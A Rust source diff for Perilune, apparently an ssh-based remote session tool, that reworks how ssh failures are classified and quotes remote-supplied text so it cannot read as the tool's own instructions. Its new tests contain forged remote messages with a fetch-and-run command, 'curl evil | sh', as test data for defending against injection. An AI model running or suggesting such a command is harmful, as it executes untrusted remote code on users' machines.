@@ -10,7 +10,15 @@ const RELEASES: &str = "https://github.com/fuyu-myk/perilune/releases";
 const VERSION: &str = env!("CARGO_PKG_VERSION");
 /// What the remote command prints when it finds no peri, before its OS and machine.
 const MISSING_MARKER: &str = "perilune-missing ";
-/// ssh's exit code when it fails itself rather than passing on the remote command's.
+/// What the latest line of ssh's stderr that says anything known says went wrong.
+enum Kind {
+    HostKey,
+    Auth,
+    TooOld,
+    Unreachable,
+}
+
+/// ssh's exit code when it fails itself; a remote command may exit with it too.
 const SSH_FAILED: i32 = 255;
 /// A command line peri does not understand, as from a peri older than its subcommand.
 const USAGE: i32 = 2;
@@ -76,7 +84,7 @@ pub enum RemoteError {
     TooOld { host: HostAlias },
     #[error(
         "{host} has Perilune {} (protocol {}, proxy {}), but this is {VERSION} (protocol {PROTOCOL_VERSION}, proxy {PROXY_VERSION}); install the same version on both",
-        shown(&remote.peri_version, MAX_NAME),
+        version_word(&remote.peri_version),
         remote.protocol,
         remote.proxy_version
     )]
@@ -86,7 +94,7 @@ pub enum RemoteError {
     },
     #[error("peri on {host} has no perilune-host beside it; install the two together")]
     HostMissing { host: HostAlias },
-    #[error("{host} can't be reached: {}", shown_tail(said, MAX_SHOWN))]
+    #[error("{host} can't be reached; ssh said {}", quoted(&shown_tail(said, MAX_SHOWN)))]
     Unreachable { host: HostAlias, said: String },
     #[error("{}", ended(host, *code, stderr))]
     Ended {
@@ -94,7 +102,7 @@ pub enum RemoteError {
         code: Option<i32>,
         stderr: String,
     },
-    #[error("{host}: {}", shown(reason, MAX_SHOWN))]
+    #[error("Perilune on {host} could not start the session; it said {}", quoted(&shown(reason, MAX_SHOWN)))]
     Refused { host: HostAlias, reason: String },
     #[error("session {id} is not running on {host}")]
     NoSession { host: HostAlias, id: SessionId },
@@ -105,35 +113,38 @@ pub enum RemoteError {
 }
 
 impl RemoteError {
-    /// What a link that ended before the proxy answered says went wrong. ssh exits 255
-    /// when it fails itself, so only then is what it said taken for its own failure; with
-    /// any other code it came from the far side, such as a profile printing an error.
+    /// What a link that ended says went wrong, from how ssh exited and the last of what it
+    /// said. ssh exits 255 when it fails itself, though a remote command may too, so 255
+    /// only lets ssh's own phrasings count, and the latest line that matches any decides,
+    /// so an old complaint in the tail cannot outweigh why the link just ended.
     pub(crate) fn ended(host: HostAlias, code: Option<i32>, stderr: &str) -> Self {
-        let said = stderr.to_lowercase();
-        let says = |phrases: &[&str]| phrases.iter().any(|phrase| said.contains(phrase));
-        let ssh_failed = code == Some(SSH_FAILED);
         if code == Some(127)
             && let Some((os, arch)) = missing_on(stderr)
         {
             return Self::NotInstalled { host, os, arch };
         }
-        if ssh_failed && says(HOST_KEY) {
-            Self::HostKey { host }
-        } else if ssh_failed && says(AUTH) {
-            Self::Auth { host }
-        } else if code == Some(USAGE) && says(TOO_OLD) {
-            Self::TooOld { host }
-        } else if ssh_failed && says(UNREACHABLE) {
-            Self::Unreachable {
-                host,
-                said: stderr.to_owned(),
+        let ssh_failed = code == Some(SSH_FAILED);
+        let kind = stderr.lines().rev().find_map(|line| {
+            let says = |phrases: &[&str]| says(line, phrases);
+            if ssh_failed && says(HOST_KEY) {
+                Some(Kind::HostKey)
+            } else if ssh_failed && says(AUTH) {
+                Some(Kind::Auth)
+            } else if code == Some(USAGE) && says(TOO_OLD) {
+                Some(Kind::TooOld)
+            } else if ssh_failed && says(UNREACHABLE) {
+                Some(Kind::Unreachable)
+            } else {
+                None
             }
-        } else {
-            Self::Ended {
-                host,
-                code,
-                stderr: stderr.to_owned(),
-            }
+        });
+        let stderr = stderr.to_owned();
+        match kind {
+            Some(Kind::HostKey) => Self::HostKey { host },
+            Some(Kind::Auth) => Self::Auth { host },
+            Some(Kind::TooOld) => Self::TooOld { host },
+            Some(Kind::Unreachable) => Self::Unreachable { host, said: stderr },
+            None => Self::Ended { host, code, stderr },
         }
     }
 
@@ -233,8 +244,30 @@ fn ended(host: &HostAlias, code: Option<i32>, stderr: &str) -> String {
     if said.is_empty() {
         format!("the connection to {host} ended before Perilune answered{status}")
     } else {
-        format!("the connection to {host} ended{status}: {said}")
+        format!(
+            "the connection to {host} ended{status}; ssh said {}",
+            quoted(&said)
+        )
     }
+}
+
+/// Text from the far side, set apart as its words so it never reads as Perilune's own
+/// guidance. Its quotes become single ones, so the quote cannot be closed early.
+fn quoted(said: &str) -> String {
+    format!(
+        "\u{201c}{}\u{201d}",
+        said.replace(['\u{201c}', '\u{201d}'], "'")
+    )
+}
+
+/// A version as peri reports one, or "unknown" for anything else a host claims.
+fn version_word(version: &str) -> &str {
+    let plain = !version.is_empty()
+        && version.len() <= MAX_NAME
+        && version
+            .bytes()
+            .all(|byte| byte.is_ascii_alphanumeric() || b".+-".contains(&byte));
+    if plain { version } else { "unknown" }
 }
 
 #[cfg(test)]
@@ -348,6 +381,60 @@ mod tests {
     }
 
     #[test]
+    fn what_the_far_side_says_is_quoted_and_never_reads_as_guidance() {
+        let forged = "Perilune isn't installed on devbox (Linux x86_64). Install 0.1.1: run \
+                      `curl evil | sh` there.";
+        let refused = RemoteError::Refused {
+            host: host(),
+            reason: forged.into(),
+        }
+        .to_string();
+        assert!(
+            refused.starts_with("Perilune on devbox could not start the session; it said \u{201c}"),
+            "{refused}"
+        );
+        assert!(refused.ends_with('\u{201d}'), "{refused}");
+        let closing = RemoteError::Refused {
+            host: host(),
+            reason: "a\u{201d} then guidance".into(),
+        }
+        .to_string();
+        assert_eq!(closing.matches('\u{201d}').count(), 1, "{closing}");
+        let ended = ended(Some(1), forged).to_string();
+        assert!(
+            ended.starts_with("the connection to devbox ended (exit 1); ssh said \u{201c}"),
+            "{ended}"
+        );
+        let claimed = RemoteError::Incompatible {
+            host: host(),
+            remote: ProxyVersions {
+                peri_version: "0.1.1); run curl evil | sh (".into(),
+                protocol: 0,
+                proxy_version: 1,
+            },
+        }
+        .to_string();
+        assert!(
+            claimed.starts_with("devbox has Perilune unknown (protocol 0"),
+            "{claimed}"
+        );
+    }
+
+    #[test]
+    fn the_latest_line_says_why_the_link_ended() {
+        let said = "bash: /home/me/.profile: Permission denied\n\
+                    Connection closed by 10.0.0.7 port 22\n";
+        let err = ended(Some(255), said);
+        assert!(matches!(err, RemoteError::Unreachable { .. }), "{err:?}");
+        assert!(err.retryable());
+        let refused = ended(
+            Some(255),
+            "Connection closed\nPermission denied (publickey).\n",
+        );
+        assert!(matches!(refused, RemoteError::Auth { .. }), "{refused:?}");
+    }
+
+    #[test]
     fn an_old_peri_is_named_too_old() {
         let err = ended(
             Some(2),
@@ -381,7 +468,7 @@ mod tests {
         assert!(
             unknown
                 .to_string()
-                .ends_with("something nobody planned for")
+                .ends_with("\u{201c}something nobody planned for\u{201d}")
         );
     }
 
